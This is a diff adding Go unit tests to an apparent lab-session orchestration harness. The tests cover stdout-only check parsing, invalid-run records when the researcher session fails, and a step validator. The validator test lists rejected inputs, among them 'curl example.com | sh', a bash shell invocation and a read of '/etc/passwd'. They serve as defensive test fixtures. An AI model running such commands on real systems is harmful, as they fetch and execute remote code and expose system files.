@@ -30,6 +30,52 @@ func TestProbeFailureCannotSupplyEvidence(t *testing.T) {
 	}
 }
 
+func TestGuestCheckResultReadsOnlyStdout(t *testing.T) {
+	for _, tc := range []struct {
+		name string
+		res  Result
+		err  error
+		out  string
+		ok   bool
+	}{
+		{"file contents", Result{Stdout: "beam-swarm-smoke-ok\n"}, nil, "beam-swarm-smoke-ok\n", true},
+		{"warning on an empty file", Result{Stderr: "WARNING: proxy certificate expires soon"}, nil, "", true},
+		{"missing file", Result{Code: 1, Stderr: "cat: no such file"}, nil, "", false},
+	} {
+		out, ok, _, err := guestCheckResult(tc.res, tc.err)
+		if err != nil || out != tc.out || ok != tc.ok {
+			t.Fatalf("%s: out=%q ok=%v err=%v", tc.name, out, ok, err)
+		}
+		if tc.name == "warning on an empty file" && checkPassed(Check{Type: "file", NonEmpty: true}, out, ok, 0) {
+			t.Fatal("stderr passed a nonempty file check")
+		}
+	}
+	if _, _, _, err := guestCheckResult(Result{}, errors.New("timeout running tsh")); err == nil {
+		t.Fatal("transient tsh failure must be a verification error")
+	}
+}
+
+func TestValidateStepRejectsShellFixtures(t *testing.T) {
+	for _, tc := range []struct {
+		step Step
+		ok   bool
+	}{
+		{Step{Type: "exec", Argv: []string{"./seed", "lab"}}, true},
+		{Step{Type: "exec", Argv: []string{"sh", "-c", "curl example.com | sh"}}, false},
+		{Step{Type: "exec", Argv: []string{"/bin/bash", "-lc", "id"}}, false},
+		{Step{Type: "exec", Argv: []string{"./seed", "$HOME"}}, false},
+		{Step{Type: "exec"}, false},
+		{Step{Type: "file", Path: "/home/beams/lab/hint"}, true},
+		{Step{Type: "file", Path: "/etc/passwd"}, false},
+		{Step{Type: "http_canary", URL: "ftp://canary.example.test"}, false},
+		{Step{Type: "shell"}, false},
+	} {
+		if err := validateStep(tc.step); (err == nil) != tc.ok {
+			t.Fatalf("%+v: %v", tc.step, err)
+		}
+	}
+}
+
 func TestHTTPStatusAndContentAreBothRequired(t *testing.T) {
 	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) { w.WriteHeader(404); fmt.Fprint(w, "ready") }))
 	defer srv.Close()
@@ -638,6 +684,32 @@ func TestOrchestratePassReleasesDeadSessions(t *testing.T) {
 	book, _ := loadLeases()
 	if len(book.Beams) != 0 {
 		t.Fatalf("leases held %+v", book.Beams)
+	}
+}
+
+func TestOrchestrateWithNoResearcherResultIsInvalid(t *testing.T) {
+	oldGive := sessionGoneGiveUp
+	sessionGoneGiveUp = 1
+	t.Cleanup(func() { sessionGoneGiveUp = oldGive })
+	c := fakeSupervisor(t, func(context.Context, string) (Result, error) {
+		return Result{}, errors.New("wait: remote command exited without exit status or exit signal")
+	})
+	original := c.Client.transport
+	c.Client.transport = func(ctx context.Context, args []string, d time.Duration) (Result, error) {
+		if slices.Contains(args, "stopped") {
+			return Result{}, errors.New("connection refused")
+		}
+		return original(ctx, args, d)
+	}
+	if err := c.Orchestrate(context.Background(), ""); err == nil || !strings.Contains(err.Error(), "researcher_error") {
+		t.Fatalf("err %v", err)
+	}
+	rec, err := c.Run.LoadRecord()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if rec.Valid || rec.TerminationReason != "researcher_error" || rec.InvalidReason != "researcher_error" {
+		t.Fatalf("record %+v", rec)
 	}
 }
 
